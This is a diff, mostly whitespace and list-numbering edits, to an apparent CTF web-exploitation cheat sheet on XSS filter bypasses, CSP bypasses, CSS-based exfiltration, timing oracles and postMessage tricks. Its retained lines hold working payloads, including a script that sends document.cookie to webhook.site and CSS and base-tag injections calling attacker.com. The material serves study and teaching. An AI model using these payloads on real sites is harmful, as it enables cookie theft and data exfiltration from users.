@@ -3,6 +3,7 @@
 Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles, HMAC bypass, CSP bypasses, and XSSI techniques.
 
 ## Table of Contents
+
 - [Unicode Case Folding XSS Bypass (UNbreakable 2026)](#unicode-case-folding-xss-bypass-unbreakable-2026)
 - [CSS Font Glyph Width + Container Query Exfiltration (UNbreakable 2026)](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
 - [Hyperscript CDN CSP Bypass (UNbreakable 2026)](#hyperscript-cdn-csp-bypass-unbreakable-2026)
@@ -30,16 +31,19 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 **Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`) only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
 
 **Payload:**
+
 ```html
 <ſcript>location='https://webhook.site/ID?c='+document.cookie</ſcript>
 ```
 
 **How it works:**
+
 1. Flask regex checks for `<script` -- `<ſcript` does not match (ſ ≠ s in ASCII regex)
 2. Go's `strings.EqualFold` canonicalizes `ſ` to `s`, treating `<ſcript>` as `<script>`
 3. Frontend inserts via `innerHTML` -- browser parses the now-valid script tag
 
 **Other Unicode folding pairs for bypass:**
+
 - `ſ` (U+017F) -> `s` / `S`
 - `ı` (U+0131) -> `i` / `I`
 - `ﬁ` (U+FB01) -> `fi`
@@ -54,15 +58,17 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 **Pattern (larpin):** Exfiltrate inline script content (e.g., `window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses custom font glyph widths and CSS container queries as an oracle.
 
 **Technique:**
+
 1. **Target selection** -- CSS selector targets inline script: `script:not([src]):has(+script[src*='purify'])`
 2. **Custom font** -- Each character glyph has a unique advance width: `width = (char_index + 1) * 1536` font units
 3. **Container query oracle** -- Wrapping element uses `container-type: inline-size`. Container queries match specific width ranges to trigger background-image requests:
+
 ```css
 @container (min-width: 150px) and (max-width: 160px) {
   .probe { background: url('https://attacker.com/?char=a&pos=0'); }
 }
 ```
-4. **Per-character probing** -- Iterate positions, each probe narrows to one character based on measured width
+1. **Per-character probing** -- Iterate positions, each probe narrows to one character based on measured width
 
 **Key insight:** CSS container queries (no JavaScript needed) combined with custom font metrics create a pixel-perfect oracle for text content. Works even under strict CSP that blocks all scripts.
 
@@ -73,12 +79,14 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 **Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript (`_hyperscript`) processes `_=` attributes client-side after HTML sanitization, enabling post-sanitization code execution.
 
 **Payload:**
+
 ```html
 <script src="https://cdnjs.cloudflare.com/ajax/libs/hyperscript/0.9.12/hyperscript.min.js"></script>
 <div _="on load fetch '/api/ticket' then put document.cookie into its body"></div>
 ```
 
 **How it works:**
+
 1. HTML passes sanitizer (no inline script, no event handlers)
 2. Hyperscript library loads from CDN (allowed by CSP)
 3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral directives
@@ -93,6 +101,7 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 **Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where verification involves expensive PBKDF2 (3M iterations). Mismatches return fast; matches run the full KDF, creating a measurable timing difference.
 
 **Exfiltration via postMessage:**
+
 1. Open target page in a popup
 2. For each character position, probe all candidates (`a-z0-9_}`)
 3. Measure round-trip time via `postMessage` / response timing
@@ -121,6 +130,7 @@ async function probeChar(known, candidates) {
 **Pattern:** Application builds request URLs client-side with an HMAC parameter. The secret key is hardcoded in obfuscated JavaScript.
 
 **Attack steps:**
+
 1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools pretty-print)
 2. Locate the signing function and extract the hardcoded secret
 3. Use the leaked function directly in browser console to forge valid signatures for arbitrary requests
@@ -143,7 +153,7 @@ var forgedUrl = "/load?p=index.php&s=" + calcSHA1("index.php" + "Ace in the Hole
 
 ## Terminal Control Character Obfuscation (SECCON 2015)
 
-Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08 ` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
+Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
 
 ```python
 import socket
@@ -190,12 +200,15 @@ Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http -
 **Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict script execution to nonced scripts. However, the CSP is missing the `base-uri` directive. If you can inject HTML before a nonced script that loads from a relative URL, inject a `<base>` tag to redirect the relative URL to your server.
 
 **Vulnerable CSP:**
+
 ```text
 Content-Security-Policy: script-src 'nonce-abc123'; default-src 'self'
 ```
+
 Notice: no `base-uri` directive.
 
 **Vulnerable page HTML:**
+
 ```html
 <!-- Attacker injects here via stored XSS, parameter injection, etc. -->
 <base href="https://attacker.com/">
@@ -204,12 +217,14 @@ Notice: no `base-uri` directive.
 ```
 
 **How it works:**
+
 1. The `<base href="https://attacker.com/">` tag changes the base URL for all relative URLs on the page
 2. When the browser encounters `<script nonce="abc123" src="test.js">`, it resolves `test.js` relative to the new base -> `https://attacker.com/test.js`
 3. The script has a valid nonce, so CSP allows it
 4. The script loads from the attacker's server, executing arbitrary JavaScript
 
 **Exploit setup:**
+
 ```python
 # Host malicious test.js on attacker server
 # test.js content:
@@ -221,6 +236,7 @@ fetch('/api/flag')
 ```
 
 **Injection payload:**
+
 ```html
 <base href="https://attacker.com/">
 ```
@@ -238,6 +254,7 @@ fetch('/api/flag')
 ## XSSI via JSONP Callback with Cloud Function Exfiltration (BSidesSF 2026)
 
 **Pattern (three-questions-3):** Multi-stage attack chain:
+
 1. **Cookie hash inversion:** User ID cookie is `SHA1(numeric_id)` where ID is a small integer (1-100000). Brute-force the hash to recover the numeric ID.
 2. **IDOR on debug endpoint:** `/debug/game-state?user_id=<numeric_id>` returns game state (discovered via HTML comments + robots.txt).
 3. **XSSI exfiltration:** The admin's game state is exfiltrated via Cross-Site Script Inclusion. A JSONP-like endpoint (`/characters.js?callback=leak`) wraps response data in a function call. Inject a `<script src>` tag via an admin message feature that loads this endpoint with a custom callback, which forwards the data to an attacker-controlled cloud function.
@@ -316,6 +333,7 @@ window.XMLHttpRequest = iframe.contentWindow.XMLHttpRequest;
 **Pattern:** Chrome normalizes certain Unicode characters to ASCII equivalents during URL processing (IDNA/punycode normalization). This can bypass length restrictions or character filters imposed by the application on domain names or URL components.
 
 **Fuzzing for Unicode-to-ASCII mappings:**
+
 ```python
 # Fuzz Unicode chars that Chrome normalizes to specific ASCII
 import unicodedata
@@ -334,6 +352,7 @@ for r in results:
 ```
 
 **Known useful mappings:**
+
 ```text
 # Characters that normalize to ASCII equivalents:
 U+FF41 (ａ) -> a    # Fullwidth Latin Small Letter A
@@ -347,6 +366,7 @@ U+FF1A (：) -> :    # Fullwidth Colon
 ```
 
 **Exploit scenario:**
+
 ```python
 # Application enforces max 6-character domain
 # Unicode domain uses 6 chars but normalizes to 8+ ASCII chars
@@ -410,6 +430,7 @@ r = requests.get(TARGET, headers={"Referer": xss_payload})
 ```
 
 **Combining with WebRTC internal IP leak:**
+
 ```javascript
 // WebRTC ICE candidates leak internal IPs without user interaction
 // Inject this payload to discover internal network topology
@@ -487,6 +508,7 @@ for length in range(4, 9):
 ```
 
 **Known collision pairs:**
+
 ```text
 "Aa"   == "BB"        (hashCode = 2112)
 "AaBB" == "BBAa"      (longer collision)
@@ -494,6 +516,7 @@ for length in range(4, 9):
 ```
 
 **Systematic collision generation:**
+
 ```python
 # For any two characters a, b where ord(a)*31 + ord(b) == ord(c)*31 + ord(d):
 # The strings ending in "ab" and "cd" will have the same hash contribution
@@ -576,6 +599,7 @@ app.run(host='0.0.0.0', port=80)
 ```
 
 **Limitations and workarounds:**
+
 ```text
 # unicode-range leaks character SET, not order or count
 # Leaked: {a, c, f, g, l, _} from "flag_cfg" — no positional info
@@ -595,6 +619,7 @@ app.run(host='0.0.0.0', port=80)
 **Pattern:** When a web application validates `postMessage` origins, a `data:` URI iframe has a `null` origin that bypasses same-origin checks. Many postMessage handlers check `event.origin !== expected` but don't account for `null` origins, allowing injection from a sandboxed context.
 
 **Vulnerable handler pattern:**
+
 ```javascript
 // Target application's message handler:
 window.addEventListener('message', function(event) {
@@ -607,6 +632,7 @@ window.addEventListener('message', function(event) {
 ```
 
 **Exploit via data: URI iframe:**
+
 ```html
 <iframe src="data:text/html,<script>
 var w = window.open('http://target/page');
@@ -619,6 +645,7 @@ setTimeout(function(){
 ```
 
 **Alternative: sandboxed iframe approach:**
+
 ```html
 <!-- sandbox attribute without allow-same-origin also produces null origin -->
 <iframe sandbox="allow-scripts" srcdoc="
@@ -661,11 +688,13 @@ setTimeout(function(){
 **Pattern (Mimisbrunnr):** Endpoint `/xss?xss=<payload>&mimis=<mime>` echoes `payload` with an attacker-chosen `Content-Type`. CSP is `script-src 'self'` and `X-Content-Type-Options: nosniff` is set, so normal XSS injection is blocked. But by choosing `mimis=application/javascript` (or Chrome's permissive `jscript`), the same-origin response becomes loadable as a script via `<script src="/xss?...&mimis=jscript">`.
 
 **Exploit:**
+
 ```html
 <!-- Served by attacker's XSS injection point (another endpoint on the same origin) -->
 <script src="/xss?xss=function%20WELCOME(){};var%20oooooo=0;/*&mimis=jscript"></script>
 <script src="/xss?xss=*/payload;//&mimis=jscript"></script>
 ```
+
 - The first request smuggles harmless tokens that also open a block comment (`/*`).
 - The second request closes the comment (`*/`) and runs the real payload.
 - Because both responses come from `self`, `script-src 'self'` is satisfied even though the browser would normally have rejected them for having a different Content-Type without `nosniff`.
@@ -681,6 +710,7 @@ setTimeout(function(){
 **Pattern:** XSS on a React-rendered page cannot directly read server-side state, but every DOM node managed by React carries a property named `__reactInternalInstance$<random>` that links back to the React Fiber node. From there, `.return.stateNode.state` (or `.memoizedState` in newer versions) exposes component state that was never serialized into HTML.
 
 **Exfiltration payload:**
+
 ```javascript
 const key = Object.keys(document.querySelector('[data-react-root]'))
   .find(k => k.startsWith('__reactInternalInstance$'));
